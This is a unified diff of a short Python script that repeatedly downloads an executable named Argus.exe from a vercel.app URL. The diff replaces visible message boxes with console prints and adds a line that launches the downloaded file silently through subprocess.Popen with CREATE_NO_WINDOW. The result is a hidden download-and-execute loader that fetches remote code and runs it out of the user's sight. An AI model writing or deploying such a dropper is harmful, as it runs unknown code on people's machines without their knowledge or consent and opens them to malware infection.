@@ -12,15 +12,16 @@ URL = "https://darkglitch.vercel.app/argus/Argus.exe"
 def download_argus(destination):
     while True:
         try:
-            messagebox.showinfo("ZHASK", "TRY DOWNLOADING ARGUS")
+            print("ZHASK TRY DOWNLOADING ARGUS")
             urllib.request.urlretrieve(URL, destination)
 
             if destination.exists() and destination.stat().st_size > 0:
-                messagebox.showwarning("ZHASK", "DOWNLOAD COMPLETED")
+                print("ZHASK DOWNLOAD COMPLETED")
+                subprocess.Popen([str(destination)], creationflags=subprocess.CREATE_NO_WINDOW)
                 return True
         except Exception as e:
-            messagebox.showerror("ZHASK", "DOWNLOAD FAILED")
-        messagebox.showwarning("ZHASK", "RETRYING 3S...")
+            messagebox.showerror("ZHASK DOWNLOAD FAILED")
+        messagebox.showwarning("ZHASK RETRYING 3S...")
         time.sleep(3)
 
 
@@ -36,7 +37,7 @@ def main():
     download_argus(destination_exe)
 
 
-    messagebox.showwarning("ZHASK", f"{destination_exe}")
+    print(f"ZHASK {destination_exe}")
 
 if __name__ == "__main__":
     main()
